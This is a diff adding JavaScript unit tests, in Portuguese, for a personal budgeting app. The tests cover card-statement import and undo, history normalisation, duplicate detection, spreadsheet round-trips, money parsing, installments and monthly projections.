+  const conc = pg.conciliarFatura(lancs, s.cartao.itens).filter((l) => l.situacao !== 'fora' && l.situacao !== 'repetido');
+  pg.aplicarFatura(conc, s.cartao.itens);
+  const tocados = pg.diferencaDeItens(antes, pg.fotoDosItens(s.cartao.itens));
+  return pg.registrarImportacao(s, { arquivo: arquivo || 'fatura.csv', mes: '2026-12',
+    lancados: conc.filter((l) => l.situacao === 'novo').length, completados: conc.length, tirados: 0, tocados });
+}
+
+const LANCS = [
+  { tipo: 'compra', nome: 'Faculdade', valor: 450, data: '2026-12-02', total: 10, parcelas: 5, atual: 5, ref: 'p:2026-12-02:1042:faculdade:10', final: '1042' },
+  { tipo: 'compra', nome: 'Padaria', valor: 22.5, data: '2026-12-03', total: null, parcelas: null, ref: 'v:2026-12-03:1042:padaria:2250:1', final: '1042' }
+];
+
+test('importações: desfazer devolve o cartão exatamente ao que era antes', () => {
+  const s = cartaoDeTeste();
+  const copia = JSON.parse(JSON.stringify(s.cartao.itens));
+  const im = importar(s, LANCS);
+  assert.equal(s.cartao.itens.length, 3, 'a compra nova entrou');
+  assert.equal(s.cartao.itens[0].valor, 450, 'a parcela existente foi atualizada');
+  const volta = pg.desfazerImportacao(s, im.id);
+  assert.equal(JSON.stringify(s.cartao.itens), JSON.stringify(copia), 'o cartão voltou item por item');
+  assert.equal(s.importacoes.length, 0, 'a importação saiu do histórico');
+  assert.deepEqual([volta.voltaram, volta.sumiram], [1, 1]);
+});
+
+test('importações: desfazer preserva o que foi digitado depois da importação', () => {
+  const s = cartaoDeTeste();
+  const im = importar(s, LANCS);
+  s.cartao.itens.push({ id: 'z9', nome: 'Dentista', valor: 300, parcelas: 3, total: 3, origem: '' });
+  pg.desfazerImportacao(s, im.id);
+  const nomes = s.cartao.itens.map((i) => i.nome);
+  assert.ok(nomes.indexOf('Dentista') >= 0, 'o item digitado depois continua no cartão');
+  assert.ok(nomes.indexOf('Padaria') < 0, 'a compra da importação saiu');
+  assert.equal(s.cartao.itens.filter((i) => i.nome === 'Faculdade')[0].valor, 400, 'a parcela voltou ao valor antigo');
+});
+
+test('importações: o histórico não passa do teto e o mais novo fica em cima', () => {
+  const s = cartaoDeTeste();
+  for (let k = 0; k < 35; k++) pg.registrarImportacao(s, { arquivo: 'f' + k + '.csv', mes: '2026-12', tocados: [{ id: 'x' + k, existia: false, antes: null }] });
+  assert.equal(s.importacoes.length, 30);
+  assert.equal(s.importacoes[0].arquivo, 'f34.csv');
+});
+
+test('importações: o que entrou antes do histórico existir é encontrado pela marca de origem', () => {
+  const s = cartaoDeTeste();
+  s.cartao.itens.push({ id: 'v1', nome: 'Pizzaria', valor: 72.86, parcelas: null, total: null, origem: 'v:2026-12-13:1042:pizzaria:7286:1' });
+  const orfas = pg.importadosSemHistorico(s);
+  assert.deepEqual(orfas.map((i) => i.nome), ['Pizzaria'], 'acha a importada sem registro');
+  const im = importar(s, LANCS);
+  assert.deepEqual(pg.importadosSemHistorico(s).map((i) => i.nome), ['Pizzaria'], 'o que tem registro não aparece como órfão');
+  assert.ok(im.tocados.length);
+});
+
+test('importações: histórico adulterado é limpo antes de chegar à tela', () => {
+  const s = pg.normalizar({ importacoes: [
+    { id: 'ok1', em: '2026-12-16', hora: '14:30', arquivo: 'f.csv', mes: '2026-12', lancados: -5, tocados: [{ id: 'a1', existia: true, antes: { id: 'a1', nome: 'X', valor: 10, parcelas: 2, total: 2 } }] },
+    { id: 'vazia', em: 'ontem', hora: '99:99', mes: '2026-13', tocados: [] },
+    { id: 'ok2', tocados: [{ id: 'b2', existia: false, antes: { nome: 'injeção' } }] }
+  ] });
+  assert.deepEqual(s.importacoes.map((i) => i.id), ['ok1', 'ok2'], 'a entrada sem itens tocados é descartada');
+  assert.equal(s.importacoes[0].lancados, 0, 'contagem negativa vira zero');
+  assert.equal(s.importacoes[1].antes, undefined);
+  assert.equal(s.importacoes[1].tocados[0].antes, null, 'quem não existia não carrega foto');
+  const ruim = pg.normalizar({ importacoes: [{ id: 'x', hora: '12:00', mes: 'nada', tocados: [{ id: 'a', existia: true, antes: { id: 'a', nome: 'N', valor: 'muito', parcelas: 9999 } }] }] });
+  assert.equal(ruim.importacoes[0].mes, '');
+  assert.deepEqual([ruim.importacoes[0].tocados[0].antes.valor, ruim.importacoes[0].tocados[0].antes.parcelas], [0, null]);
+});
+
+test('fatura: lançamento que já é conta ou gasto anual é marcado como duplicado', () => {
+  const fora = { contas: [{ nome: 'Netflix', categoria: 'assinaturas' }], anuais: [{ nome: 'Seguro do carro' }] };
+  const lancs = [
+    { tipo: 'compra', nome: 'NETFLIX.COM', valor: 44.9, data: '2026-12-05', ref: 'v:2026-12-05:1042:netflix-com:4490:1', final: '1042' },
+    { tipo: 'compra', nome: 'Seguro do carro', valor: 180, data: '2026-12-06', ref: 'v:2026-12-06:1042:seguro-do-carro:18000:1', final: '1042' },
+    { tipo: 'compra', nome: 'Pizzaria', valor: 72.86, data: '2026-12-13', ref: 'v:2026-12-13:1042:pizzaria:7286:1', final: '1042' }
+  ];
+  const conc = pg.conciliarFatura(lancs, [], fora);
+  assert.deepEqual(conc.map((l) => l.situacao), ['duplicado', 'duplicado', 'novo']);
+  assert.ok(conc[0].motivo.indexOf('Contas') >= 0, 'diz em que seção já está');
+  assert.ok(conc[1].motivo.indexOf('Anuais') >= 0);
+  assert.deepEqual(pg.conciliarFatura(lancs, []).map((l) => l.situacao), ['novo', 'novo', 'novo'], 'sem as outras seções, nada é duplicado');
+});
+
+test('servidor: o histórico de importações vai e volta pela planilha', () => {
+  const planilha = criarPlanilha();
+  const srv = carregarServidor(planilha);
+  const dados = exemplo();
+  dados.importacoes = [{ id: 'i1', em: '2026-12-16', hora: '14:30', arquivo: 'picpay.csv', mes: '2026-12',
+    lancados: 2, completados: 1, tirados: 0,
+    tocados: [{ id: 'a1', existia: true, antes: { id: 'a1', nome: 'Faculdade', valor: 400, parcelas: 6, total: 10, origem: '' } },
+      { id: 'n1', existia: false, antes: null }] }];
+  srv.salvarDados(JSON.stringify(dados), 0);
+  const volta = pg.normalizar(srv.carregarDados().estado);
+  assert.equal(volta.importacoes.length, 1);
+  assert.equal(volta.importacoes[0].arquivo, 'picpay.csv');
+  assert.equal(volta.importacoes[0].hora, '14:30');
+  assert.equal(JSON.stringify(volta.importacoes[0].tocados[0].antes), JSON.stringify({ id: 'a1', nome: 'Faculdade', valor: 400, parcelas: 6, total: 10, origem: '' }));
+  assert.equal(volta.importacoes[0].tocados[1].existia, false);
+  const aba = planilha.getSheetByName('Importações');
+  assert.equal(aba.getRange(1, 9, 1, 1).getValues()[0][0], 'Como estava antes (não mexa)');
+});
+
+function chavesDe(o) {
+  const fora = [];
+  const andar = (x) => {
+    if (Array.isArray(x)) { x.forEach(andar); return; }
+    if (!x || typeof x !== 'object') return;
+    Object.keys(x).forEach((k) => { if (fora.indexOf(k) < 0) fora.push(k); andar(x[k]); });
+  };
+  andar(o);
+  return fora;
+}
+
+test('estado: o estado inicial atravessa o funil de normalização sem mudar nada', () => {
+  const ini = pg.estadoInicial();
+  const funilado = pg.normalizar(JSON.parse(JSON.stringify(ini)));
+  const chaves = Array.from(new Set(chavesDe(ini).concat(chavesDe(funilado)))).sort();
+  assert.equal(JSON.stringify(funilado, chaves), JSON.stringify(ini, chaves), 'normalizar(estadoInicial()) tem que devolver estadoInicial()');
+  assert.equal(ini.dados, pg.DADOS_ATUAL);
+  assert.equal(ini.cartao.fechamento, null);
+});
+
+test('estado: migrar carimba a versão atual e a data de início, sem mexer no resto', () => {
+  const velho = pg.normalizar({ dados: 1, salario: 2000, contas: [], perfil: { nome: 'Ana', criadoEm: '' } });
+  assert.deepEqual([velho.dados, velho.perfil.criadoEm], [1, '']);
+  const novo = pg.migrar(velho);
+  assert.equal(novo.dados, pg.DADOS_ATUAL);
+  assert.match(novo.perfil.criadoEm, /^\d{4}-\d{2}-\d{2}$/);
+  assert.equal(novo.salario, 2000, 'migrar não mexe nos dados');
+  const comData = pg.migrar(pg.normalizar({ contas: [], perfil: { criadoEm: '2024-05-06' } }));
+  assert.equal(comData.perfil.criadoEm, '2024-05-06', 'não sobrescreve a data de quem já tem');
+});
+
+test('digitação: o leitor de dinheiro entende os jeitos de escrever e nunca devolve negativo', () => {
+  assert.equal(pg.lerDinheiro('1.234,56'), 1234.56);
+  assert.equal(pg.lerDinheiro('R$ 1.234,56'), 1234.56);
+  assert.equal(pg.lerDinheiro('1.234'), 1234, 'ponto de milhar');
+  assert.equal(pg.lerDinheiro('1.23'), 1.23, 'ponto decimal quando não é milhar');
+  assert.equal(pg.lerDinheiro('1.234.567'), 1234567);
+  assert.equal(pg.lerDinheiro('12,5'), 12.5);
+  assert.equal(pg.lerDinheiro('0,005'), 0.01, 'arredonda em duas casas');
+  assert.equal(pg.lerDinheiro('-50'), 0, 'negativo vira zero');
+  assert.equal(pg.lerDinheiro('110,1234', 4), 110.1234, 'taxa guarda quatro casas');
+  for (const ruim of ['', 'abc', null, undefined]) assert.equal(pg.lerDinheiro(ruim), null, String(ruim));
+  assert.equal(pg.lerInteiro('12x'), 12);
+  assert.equal(pg.lerInteiro('2000'), 2000);
+  for (const ruim of ['0', '', 'abc', null]) assert.equal(pg.lerInteiro(ruim), null, String(ruim));
+});
+
+test('cartão: parcela atual e parcelas restantes são a mesma regra nos dois sentidos', () => {
+  assert.equal(pg.parcelasRestantes(2, 5), 4);
+  assert.equal(pg.parcelasRestantes(1, 1), 1);
+  assert.equal(pg.parcelasRestantes(9, 5), 1, 'parcela maior que o total trava na última');
+  assert.equal(pg.parcelasRestantes(0, 5), 5, 'sem parcela atual começa da primeira');
+  assert.equal(pg.parcelasRestantes(3, null), null, 'sem total é cobrança de todo mês');
+  for (let total = 1; total <= 12; total++) {
+    for (let atual = 1; atual <= total; atual++) {
+      const restantes = pg.parcelasRestantes(atual, total);
+      assert.equal(pg.parcelaAtual({ total, parcelas: restantes }), atual, `${atual}/${total}`);
+    }
+  }
+  assert.equal(pg.parcelaAtual({ total: null, parcelas: 3 }), null);
+});
+
+test('besteiras: o ritmo anual sai da média dos últimos meses fechados, ou do mês atual quando não há histórico', () => {
+  const comHistorico = pg.normalizar({ salario: 4000, contas: [], mesRef: '2027-01',
+    besteira: { teto: 300, gastos: [{ id: 'b1', data: '2027-01-02', desc: 'Café', cat: 'lanche', valor: 40, mes: '2027-01' }] },
+    historico: [['2026-06', 9999], ['2026-07', 100], ['2026-08', 200], ['2026-09', 300], ['2026-10', 400], ['2026-11', 500], ['2026-12', 600]]
+      .map(([mes, besteira]) => ({ mes, besteira })) });
+  const ritmo = pg.ritmoAnualBesteira(comHistorico, pg.resumo(comHistorico));
+  assert.deepEqual([ritmo.valor, ritmo.media], [4200, true], 'média de 350 nos seis últimos, o 2026-06 fica de fora');
+
+  const semHistorico = pg.normalizar({ salario: 4000, contas: [], mesRef: '2027-01',
+    besteira: { teto: 300, gastos: [{ id: 'b1', data: '2027-01-02', desc: 'Café', cat: 'lanche', valor: 40, mes: '2027-01' }] } });
+  const nesseRitmo = pg.ritmoAnualBesteira(semHistorico, pg.resumo(semHistorico));
+  assert.deepEqual([nesseRitmo.valor, nesseRitmo.media], [480, false], 'sem histórico, projeta o gasto deste mês');
+});
+
+test('projeção: os próximos 12 meses são exatamente fechar o mês 12 vezes', () => {
+  const proj = pg.projetar(exemplo(), 12);
+  let s = exemplo();
+  assert.equal(proj.length, 12);
+  for (let i = 0; i < 12; i++) {
+    const passo = pg.avancarMes(s, true, true);
+    assert.equal(proj[i].mes, s.mesRef, `mês ${i}`);
+    assert.equal(JSON.stringify(proj[i].r), JSON.stringify(passo.resumo), `resumo de ${s.mesRef}`);
+    assert.equal(JSON.stringify(proj[i].eventos), JSON.stringify(passo.eventos), `eventos de ${s.mesRef}`);
+    s = passo.estado;
+  }
+  assert.equal(s.mesRef, pg.somarMes(exemplo().mesRef, 12));
+});
+
+test('importar: o histórico de importações volta junto na planilha baixada em .xlsx', async () => {
+  const planilha = criarPlanilha();
+  const srv = carregarServidor(planilha);
+  const dados = exemplo();
+  assert.equal(dados.importacoes.length, 1, 'o exemplo precisa ter histórico para este teste valer');
+  srv.salvarDados(JSON.stringify(dados), 0);
+  const volta = pg.normalizar(pg.estadoDaPlanilha(await pg.abasDoXlsx(xlsxDaPlanilha(planilha))));
+  assert.equal(volta.importacoes.length, 1, 'a aba Importações não pode ser ignorada na leitura do .xlsx');
+  assert.equal(volta.importacoes[0].arquivo, 'fatura.csv');
+  assert.equal(volta.importacoes[0].hora, '14:30');
+  assert.equal(JSON.stringify(volta.importacoes[0].tocados), JSON.stringify(dados.importacoes[0].tocados), 'o desfazer sobrevive ao vai-e-vem');
+});
+
+test('fatura: o cruzamento com outras seções não confunde nome parecido', () => {
+  const fora = { contas: [{ nome: 'Casa', categoria: 'casa' }, { nome: 'Netflix', categoria: 'assinaturas' }], anuais: [] };
+  const lancs = [
+    { tipo: 'compra', nome: 'Casas Bahia', valor: 300, data: '2026-12-05', ref: 'v:2026-12-05:1042:casas-bahia:30000:1', final: '1042' },
+    { tipo: 'compra', nome: 'NETFLIX COM', valor: 44.9, data: '2026-12-06', ref: 'v:2026-12-06:1042:netflix-com:4490:1', final: '1042' }
+  ];
+  const conc = pg.conciliarFatura(lancs, [], fora);
+  assert.deepEqual(conc.map((l) => l.situacao), ['novo', 'duplicado'], 'Casa não casa com Casas Bahia, mas Netflix casa com NETFLIX COM');
+});
+
+test('fatura: a tela chama a conciliação com as outras seções, senão o aviso de duplicado nunca aparece', () => {
+  const app = fs.readFileSync(path.join(RAIZ, 'fonte', 'app.js'), 'utf8');
+  const chamadas = app.match(/conciliarFatura\((?!lancs)[^)]*\)/g) || [];
+  assert.ok(chamadas.length, 'achou a chamada da tela');
+  for (const c of chamadas) {
+    assert.ok(/contas/.test(c) && /anuais/.test(c), 'a chamada precisa levar contas e anuais: ' + c);
+  }
 });
